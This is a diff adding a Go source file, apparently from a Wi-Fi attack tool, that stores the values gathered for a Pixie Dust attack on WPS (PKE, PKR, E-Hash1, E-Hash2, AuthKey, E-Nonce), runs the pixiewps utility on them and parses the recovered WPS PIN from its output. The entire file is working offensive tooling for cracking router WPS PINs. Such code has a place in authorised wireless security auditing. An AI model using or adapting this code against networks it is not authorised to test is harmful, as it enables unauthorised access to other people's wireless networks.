@@ -1,0 +1,67 @@
+// Package pixie stores Pixie Dust attack data and runs the pixiewps utility.
+package pixie
+
+import (
+	"fmt"
+	"os/exec"
+	"strings"
+)
+
+// Data holds values collected for a Pixie Dust attack.
+type Data struct {
+	PKE     string
+	PKR     string
+	EHash1  string
+	EHash2  string
+	AuthKey string
+	ENonce  string
+}
+
+// Clear resets all fields.
+func (d *Data) Clear() { *d = Data{} }
+
+// GotAll reports whether all required fields are present.
+func (d *Data) GotAll() bool {
+	return d.PKE != "" && d.PKR != "" && d.ENonce != "" &&
+		d.AuthKey != "" && d.EHash1 != "" && d.EHash2 != ""
+}
+
+// Cmd builds the argument list for running pixiewps.
+func (d *Data) Cmd(fullRange bool) []string {
+	args := []string{
+		"--pke", d.PKE,
+		"--pkr", d.PKR,
+		"--e-hash1", d.EHash1,
+		"--e-hash2", d.EHash2,
+		"--authkey", d.AuthKey,
+		"--e-nonce", d.ENonce,
+	}
+	if fullRange {
+		args = append(args, "--force")
+	}
+	return args
+}
+
+// Run executes pixiewps and returns the recovered PIN.
+func (d *Data) Run(showcmd, fullRange bool) (string, bool) {
+	args := d.Cmd(fullRange)
+	if showcmd {
+		fmt.Println("pixiewps " + strings.Join(args, " "))
+	}
+	cmd := exec.Command("pixiewps", args...)
+	out, _ := cmd.Output()
+	fmt.Println(string(out))
+	if cmd.ProcessState != nil && cmd.ProcessState.ExitCode() == 0 {
+		for _, line := range strings.Split(string(out), "\n") {
+			if strings.Contains(line, "[+]") && strings.Contains(line, "WPS pin") {
+				parts := strings.Split(line, ":")
+				pin := strings.TrimSpace(parts[len(parts)-1])
+				if pin == "<empty>" {
+					pin = "''"
+				}
+				return pin, true
+			}
+		}
+	}
+	return "", false
+}
